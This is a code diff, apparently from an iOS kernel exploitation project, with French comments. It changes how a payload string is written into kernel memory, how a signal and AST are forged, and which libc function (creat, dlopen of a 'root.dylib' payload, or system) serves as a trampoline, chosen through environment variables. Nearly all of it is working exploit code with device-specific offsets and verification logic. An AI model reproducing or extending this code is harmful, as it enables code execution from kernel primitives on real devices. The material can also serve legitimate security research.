@@ -2131,6 +2131,26 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 krw_transport_quiesce(3000);
                 return krw_kwrite64_f2b(a, v);
             };
+            // v242 : le trampoline et la charge utile sont choisis par variable
+            // d'environnement.  /bin/sh n'existe pas sur cet appareil (mesure de
+            // nos propres journaux : « A7 /bin/sh exists=0 » et « C3 posix_spawn
+            // FAIL errno=1 ») : system() ne peut donc rien faire.  Par defaut
+            // creat(path, 1) : un appel systeme direct, sans signature ni shell,
+            // qui cree /var/tmp/T.  KRW_TRAMP=dlopen vise la dylib de charge
+            // utile ; KRW_TRAMP=system est garde pour la mesure.
+            const char *trampEnv = getenv("KRW_TRAMP");
+            const char *trampName = (trampEnv && trampEnv[0]) ? trampEnv
+                                                              : "creat";
+            const char *cmdEnv = getenv("KRW_CMD");
+            NSString *cmdPath = (cmdEnv && cmdEnv[0])
+                ? [NSString stringWithUTF8String:cmdEnv] : @"/var/tmp/T";
+            // deux copies si la charge utile est courte : elles atterrissent en
+            // ns+0 et ns+16, donc l'une est a coup sur a l'adresse passee dans
+            // x0 (frameSP + 0x1c0).  Une seule copie si elle est longue (le
+            // budget ANE ne tient pas) : on vise alors frameSP + 0x1b0, la
+            // mesure de la reference du fork.
+            size_t gCmdLen = strlen(cmdPath.fileSystemRepresentation);
+            int nCopies = (gCmdLen + 1 <= 16) ? 2 : 1;
 
             int sig = 29;                     // v242 : choisi plus bas
             uint32_t bit = 1U << (sig - 1);    // v242 : recalcule plus bas
@@ -2156,11 +2176,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // /private/var/tmp, donc elle ne peut pas supprimer une
             // preuve ancienne : on la LIT au debut du run.
             {
+                int exPre = access(
+                    proofPath.fileSystemRepresentation, F_OK);
                 NSString *pre = [NSString stringWithContentsOfFile:proofPath
                                                           encoding:NSUTF8StringEncoding
                                                              error:nil];
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_PREUVE_DEBUT present=%d contenu=%@", pre ? 1 : 0,
+                    @"S42_PREUVE_DEBUT existe=%d lisible=%d contenu=%@", (exPre == 0) ? 1 : 0, pre ? 1 : 0,
                     (pre && pre.length > 200)
                         ? [pre substringToIndex:200]
                         : (pre ?: @"(absent)")]];
@@ -2234,7 +2256,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // system n'a pas de contrainte de signature.
             NSString *dylibFull = [bundlePath
                 stringByAppendingPathComponent:@"root.dylib"];
-            NSString *cmdPath = @"id>/var/tmp/T";
+            // v242 : cmdPath est defini plus haut (KRW_CMD)
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_DYLIB chemin=%@ present=%d commande=%@", dylibFull,
                 ([[NSFileManager defaultManager]
@@ -2565,7 +2587,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 if (canInject && safe(bNeon) && (bNeon & 0xf) == 0 &&
                     bSp > 0x10000) {
                     frameSP = (bSp - 0x3d0 - 0x80) & ~0xfULL;
-                    payloadAddr = frameSP + 0x1c0;
+                    payloadAddr = frameSP +
+                        ((nCopies == 2) ? 0x1c0 : 0x1b0);
                 } else {
                     [self writeRunLog:@"S42_REJET cadre invalide"];
                     canInject = NO;
@@ -2577,7 +2600,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // s'est pas reveille depuis le dernier run.
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
-            void *sy = dlsym(RTLD_DEFAULT, "system");
+            void *sy = dlsym(RTLD_DEFAULT, trampName);
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
             if (canInject) {
@@ -2598,8 +2621,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 if (sR(bNeon + 24, &q1, 8) == KRWStatusOK) s42++;
                 // « id>/var/tmp/T » : q0 = 2f7261762f3e6469,
                 //                     q1 = 000000542f706d74
-                int intact = (q0 == 0x2f7261762f3e6469ULL &&
-                              q1 == 0x000000542f706d74ULL) ? 1 : 0;
+                char exp[16];
+                memset(exp, 0, sizeof(exp));
+                size_t nExp = (strlen(cmdPath.fileSystemRepresentation) < 16)
+                    ? strlen(cmdPath.fileSystemRepresentation) : 16;
+                memcpy(exp, cmdPath.fileSystemRepresentation, nExp);
+                uint64_t expQ0 = 0, expQ1 = 0;
+                memcpy(&expQ0, exp, 8);
+                memcpy(&expQ1, exp + 8, 8);
+                int intact = (q0 == expQ0 && q1 == expQ1) ? 1 : 0;
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_VERIF siglist=%#x sigmask=%#x ast=%#llx q0=%#llx "
                     @"q1=%#llx intact=%d charge=%#llx system=%#llx ops=%d",
@@ -2649,14 +2679,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // compris) vers ns+0.
             const char *cmd = cmdPath.fileSystemRepresentation;
             size_t cmdLen = strlen(cmd);
-            uint64_t payload[4];
+            int nq = (int)((cmdLen + 1 + 7) / 8);
+            if (nq > 16) nq = 16;
+            uint64_t payload[32];
             memset(payload, 0, sizeof(payload));
-            memcpy(payload, cmd, cmdLen);
-            memcpy(payload + 2, cmd, cmdLen);
+            for (int c = 0; c < nCopies; c++) {
+                memcpy(payload + c * nq, cmd, cmdLen);
+            }
+            int total = nq * nCopies;
             int wP = 0, wS = -1, wA = -1;
             if (canInject) {
                 krw_transport_quiesce(3000);
-                for (int k = 0; k < 4; k++) {
+                for (int k = 0; k < total; k++) {
                     if (sWb(bNeon + 16 + (uint64_t)k * 8, payload[k]) ==
                         KRWStatusOK) {
                         wP++;
@@ -2664,12 +2698,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
                 wS = sWb(bU + 0xf0, sigWord | bitw);
                 wA = sWb(bTh + 0x430, bAst | (astBSD << 32));
-                s42 += 6;
+                s42 += total + 2;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_RAFALE charge=%d/4 sig=%d ast=%d q0=%#llx q1=%#llx "
-                    @"adresse=%#llx ops=%d", wP, wS, wA, payload[0],
-                    payload[1], payloadAddr, s42]];
-                if (wP < 4 || wS != KRWStatusOK || wA != KRWStatusOK) {
+                    @"S42_RAFALE charge=%d/%d copies=%d q=%d sig=%d ast=%d "
+                    @"q0=%#llx q1=%#llx adresse=%#llx trampoline=%s ops=%d",
+                    wP, total, nCopies, nq, wS, wA, payload[0], payload[1],
+                    payloadAddr, trampName, s42]];
+                if (wP < total || wS != KRWStatusOK || wA != KRWStatusOK) {
                     [self writeRunLog:@"S42_RAFALE_INCOMPLETE"];
                     canInject = NO;
                 }
